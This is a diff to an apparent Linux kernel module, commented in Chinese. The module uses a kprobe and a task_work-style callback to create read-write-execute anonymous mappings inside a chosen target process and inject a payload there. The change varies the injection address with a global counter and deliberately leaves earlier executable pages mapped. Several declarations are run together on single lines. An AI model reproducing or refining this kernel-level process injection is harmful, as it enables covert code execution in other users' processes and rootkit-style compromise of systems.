@@ -170,7 +170,8 @@ static const struct file_operations fsd_fops = {
  * 返回用户态时取走并调用，上下文可睡眠，效果等价于 task_work_add。
  */
 static int g_priv_delivered = -1;   /* 最近一次投递成功的 fd，-1 = 无 */
-static unsigned long fsd_exec_addr; /* 已注入但尚未读回结果的 payload 地址 */static int target_pid;
+static unsigned long fsd_exec_addr; /* 已注入但尚未读回结果的 payload 地址 */
+static atomic_t exec_seq = ATOMIC_INIT(0);static int target_pid;
 static int fired;
 static bool kp_armed;
 static struct kprobe kp;
@@ -208,7 +209,13 @@ static void fsd_work_cb(struct callback_head *head)
 	return;
 #else
 	/* 1) 在目标进程里造一个 RWX 匿名映射（vm_mmap 走 current->mm，可睡眠） */
-	hint = 0x6000000000UL | (unsigned long)(current->pid & 0xfff) << 16;
+	/*
+	 * 地址必须每次递变：上一轮的 RWX 页可能还没回收（且 deliberately 不做
+	 * unmap，因为载荷可能仍在飞）。用全局递增序号 + pid 混淆出 hint。
+	 */
+	hint = 0x6000000000UL |
+	       ((unsigned long)atomic_inc_return(&exec_seq) << 16) |
+	       (0x1000UL * (current->pid & 0xf));
 	addr = (void __user *)vm_mmap(NULL, hint, FSD_PAYLOAD_LEN,
 				      PROT_READ | PROT_WRITE | PROT_EXEC,
 				      MAP_PRIVATE | MAP_ANONYMOUS | MAP_FIXED_NOREPLACE,
